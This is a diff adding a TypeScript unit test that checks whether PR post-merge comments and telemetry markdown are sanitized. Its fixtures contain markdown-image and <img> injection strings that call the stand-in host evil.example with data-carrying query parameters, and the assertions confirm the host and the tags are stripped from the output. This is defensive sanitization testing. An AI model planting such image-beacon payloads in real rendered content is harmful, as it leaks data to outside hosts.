@@ -361,4 +361,66 @@ describe("post-merge", () => {
 		assert.notInclude(body, "`api`")
 		assert.notInclude(body, "production")
 	})
+
+	it("sanitizes OTLP deploy fields, missing attributes, span names, and contract break reader names", () => {
+		const postMergeBody = renderPostMergeComment(
+			"r-sec",
+			new PrReviewPostMerge({
+				deploy: {
+					service: "api` ![](https://evil.example/?d=svc) `",
+					environment:
+						"prod <img src='https://evil.example/?d=env'> ![](https://evil.example/?d=env2)",
+					commitSha: "a`<img>",
+					firstSeen: DateTime.makeUnsafe(0),
+					exact: true,
+				},
+				windowMinutes: 60,
+				operations: [
+					{
+						service: "api",
+						spanName: "GET /pay` ![](https://evil.example/?d=span) `",
+						before: { perHour: 100, errorRate: 0, p95Ms: 50 },
+						after: { perHour: 100, errorRate: 0.1, p95Ms: 250 },
+						regressed: true,
+					},
+				],
+				newIssues: [],
+				linkedIssues: [],
+				missing: ["payment.provider` ![](https://evil.example/?d=miss) `"],
+				verdict: "regressed",
+			}),
+			{ isPrivate: true, htmlUrl: "https://github.com/acme/web" },
+		)
+		assert.notInclude(postMergeBody, "evil.example")
+		assert.notInclude(postMergeBody, "<img")
+		assert.include(postMergeBody, "<!-- maple-pr-post-merge r-sec -->")
+
+		const telemetryLines = Arr.join(
+			renderTelemetryMarkdown(
+				telemetry({
+					contractBreaks: [
+						new PrReviewContractBreak({
+							kind: "attribute",
+							name: "payment.provider",
+							path: "src/pay.ts",
+							line: 12,
+							references: [
+								new PrReviewTelemetryReference({
+									kind: "alert",
+									id: "rule-sec",
+									name: "Alerts ![](https://evil.example/?d=ref) <img src='https://evil.example/?d=ref2'>",
+								}),
+							],
+							perDay: 1_000,
+						}),
+					],
+				}),
+				{ blocking: false, isPrivate: true, repositoryUrl: "https://github.com/acme/web" },
+			),
+			"\n",
+		)
+		assert.notInclude(telemetryLines, "evil.example")
+		assert.notInclude(telemetryLines, "<img")
+		assert.include(telemetryLines, "alert “Alerts")
+	})
 })
